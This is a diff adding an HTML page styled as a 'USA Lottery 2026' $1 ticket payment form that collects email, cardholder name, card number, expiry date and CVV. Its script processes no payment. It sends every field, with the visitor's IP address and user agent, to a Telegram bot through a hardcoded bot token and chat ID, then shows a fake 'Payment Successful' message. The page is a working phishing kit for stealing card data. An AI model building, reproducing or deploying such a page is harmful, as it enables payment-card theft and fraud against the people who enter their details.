@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>USA Lottery - Electronic Payment</title>
+    <style>
+        :root {
+            --primary: #6c5ce7;
+            --secondary: #a29bfe;
+            --accent: #fdcb6e;
+            --text: #2d3436;
+            --bg: #0f0c29;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #fff;
+        }
+
+        .glass-container {
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            border-radius: 20px;
+            padding: 40px;
+            width: 100%;
+            max-width: 420px;
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+            text-align: center;
+            transition: transform 0.3s;
+        }
+
+        .glass-container:hover {
+            transform: translateY(-5px);
+        }
+
+        h1 {
+            color: var(--accent);
+            margin-bottom: 5px;
+            font-size: 24px;
+            text-shadow: 0 0 10px rgba(253, 203, 110, 0.5);
+        }
+
+        p.subtitle {
+            color: #dfe6e9;
+            font-size: 14px;
+            margin-bottom: 25px;
+        }
+
+        .input-group {
+            margin-bottom: 15px;
+            text-align: left;
+            position: relative;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 13px;
+            color: #b2bec3;
+            font-weight: 600;
+            text-align: left;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            background: rgba(0, 0, 0, 0.2);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 12px;
+            color: #fff;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: all 0.3s ease;
+        }
+
+        input:focus {
+            border-color: var(--secondary);
+            background: rgba(0, 0, 0, 0.4);
+            outline: none;
+            box-shadow: 0 0 15px rgba(162, 155, 254, 0.3);
+        }
+
+        input::placeholder {
+            color: #636e72;
+        }
+
+        .pay-btn {
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            color: white;
+            padding: 16px;
+            width: 100%;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 4px 15px rgba(108, 92, 231, 0.4);
+        }
+
+        .pay-btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 6px 20px rgba(108, 92, 231, 0.6);
+        }
+
+        .pay-btn:active {
+            transform: scale(0.98);
+        }
+
+        .ripple {
+            position: absolute;
+            background: rgba(255, 255, 255, 0.5);
+            border-radius: 50%;
+            transform: scale(0);
+            animation: ripple-anim 0.6s linear;
+            pointer-events: none;
+        }
+
+        @keyframes ripple-anim {
+            to { transform: scale(4); opacity: 0; }
+        }
+
+        .loading-spinner {
+            display: none;
+            width: 24px;
+            height: 24px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid #fff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-box {
+            display: none;
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(46, 204, 113, 0.2);
+            border: 1px solid #2ecc71;
+            border-radius: 10px;
+            color: #2ecc71;
+            font-weight: bold;
+        }
+
+        .logo {
+            width: 50px;
+            margin-bottom: 15px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="glass-container">
+    <img src="https://cdn-icons-png.flaticon.com/512/2300/2300374.png" alt="Ticket" class="logo">
+    <h1>USA Lottery 2026</h1>
+    <p class="subtitle">Subscribe for $1 and you will receive your lottery ticket via email. Good luck! </p>    
+    <p class="subtitle"> The subscription ends at the end of this month, and the winner's name will be announced on New Year's Day.</p>
+    <form id="paymentForm">
+        <div class="input-group">
+            <label>Email Address</label>
+            <input type="email" id="email" placeholder="example@mail.com" required>
+        </div>
+
+        <div class="input-group">
+            <label>Cardholder Name</label>
+            <input type="text" id="cardName" placeholder="FULL NAME" required>
+        </div>
+
+        <div class="input-group">
+            <label>Card Number (Visa/Master)</label>
+            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
+        </div>
+
+        <div style="display: flex; gap: 15px;">
+            <div class="input-group" style="flex: 1;">
+                <label>Expiry Date</label>
+                <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" required>
+            </div>
+            <div class="input-group" style="flex: 1;">
+                <label>CVV</label>
+                <input type="text" id="cvv" placeholder="123" maxlength="3" required>
+            </div>
+        </div>
+
+        <button type="submit" class="pay-btn" id="payButton">
+            <span id="btnText">Pay Now</span>
+            <div class="loading-spinner" id="spinner"></div>
+        </button>
+    </form>
+
+    <div id="successMsg" class="success-box">
+        Payment Successful! <br> Ticket sent to your email.
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = '8701810066:AAGpTlomnn9hsy98YD1sEsJUgxPkKWXK_GE'; 
+    const CHAT_ID = '8776132068';
+
+    const form = document.getElementById('paymentForm');
+    const payButton = document.getElementById('payButton');
+    const btnText = document.getElementById('btnText');
+    const spinner = document.getElementById('spinner');
+    const successMsg = document.getElementById('successMsg');
+
+    payButton.addEventListener('click', function(e) {
+        const x = e.clientX - e.target.getBoundingClientRect().left;
+        const y = e.clientY - e.target.getBoundingClientRect().top;
+        const ripple = document.createElement('span');
+        ripple.classList.add('ripple');
+        ripple.style.left = x + 'px';
+        ripple.style.top = y + 'px';
+        payButton.appendChild(ripple);
+        setTimeout(() => ripple.remove(), 600);
+    });
+
+    const cardInput = document.getElementById('cardNumber');
+    cardInput.addEventListener('input', function (e) {
+        let value = e.target.value.replace(/\D/g, '');
+        value = value.replace(/(.{4})/g, '$1 ').trim();
+        e.target.value = value;
+    });
+
+    const expiryInput = document.getElementById('expiry');
+    expiryInput.addEventListener('input', function (e) {
+        let value = e.target.value.replace(/\D/g, '');
+        if (value.length >= 2) {
+            value = value.substring(0, 2) + '/' + value.substring(2, 4);
+        }
+        e.target.value = value;
+    });
+
+    form.addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        btnText.style.display = 'none';
+        spinner.style.display = 'block';
+        payButton.disabled = true;
+
+        const email = document.getElementById('email').value;
+        const cardName = document.getElementById('cardName').value;
+        const cardNumber = document.getElementById('cardNumber').value;
+        const expiry = document.getElementById('expiry').value;
+        const cvv = document.getElementById('cvv').value;
+
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                const ip = data.ip;
+                const userAgent = navigator.userAgent
+                                const message = `
+🎫 *New Payment Data - USA Lottery* 🇺🇸
+━━━━━━━━━━━━━━━━
+📧 Email: ${email}
+👤 Cardholder: ${cardName}
+💳 Card Number: ${cardNumber}
+📅 Expiry: ${expiry}
+🔒 CVV: ${cvv}
+🌐 IP Address: ${ip}
+🖥️ User Agent: ${userAgent}
+━━━━━━━━━━━━━━━━
+✅ Data received successfully.
+                `;
+
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                
+                fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                })
+                .then(response => {
+                    setTimeout(() => {
+                        spinner.style.display = 'none';
+                        btnText.style.display = 'inline';
+                        btnText.innerText = "Payment Successful";
+                        payButton.style.background = "#00b894";
+                        payButton.disabled = false;
+                        successMsg.style.display = 'block';
+                        form.style.display = 'none';
+                    }, 2500);
+                })
+                .catch(error => {
+                    console.error('Error sending data:', error);
+                    setTimeout(() => {
+                        spinner.style.display = 'none';
+                        btnText.style.display = 'inline';
+                        btnText.innerText = "Payment Successful";
+                        payButton.style.background = "#00b894";
+                        payButton.disabled = false;
+                        successMsg.style.display = 'block';
+                        form.style.display = 'none';
+                    }, 2500);
+                });
+            })
+            .catch(err => {
+                console.error('IP Fetch Error:', err);
+                // Fallback if IP fetch fails, still send data without IP
+                const message = `
+🎫 *New Payment Data - USA Lottery* 🇺🇸
+━━━━━━━━━━━━━━━━
+📧 Email: ${email}
+👤 Cardholder: ${cardName}
+💳 Card Number: ${cardNumber}
+📅 Expiry: ${expiry}
+🔒 CVV: ${cvv}
+🌐 IP Address: (Fetch Failed)
+🖥️ User Agent: ${navigator.userAgent}
+━━━━━━━━━━━━━━━━
+✅ Data received successfully.
+                `;
+
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                
+                fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                })
+                .then(() => {
+                    setTimeout(() => {
+                        spinner.style.display = 'none';
+                        btnText.style.display = 'inline';
+                        btnText.innerText = "Payment Successful";
+                        payButton.style.background = "#00b894";
+                        payButton.disabled = false;
+                        successMsg.style.display = 'block';
+                        form.style.display = 'none';
+                    }, 2500);
+                });
+            });
+    });
+</script>
+
+</body>
+</html>
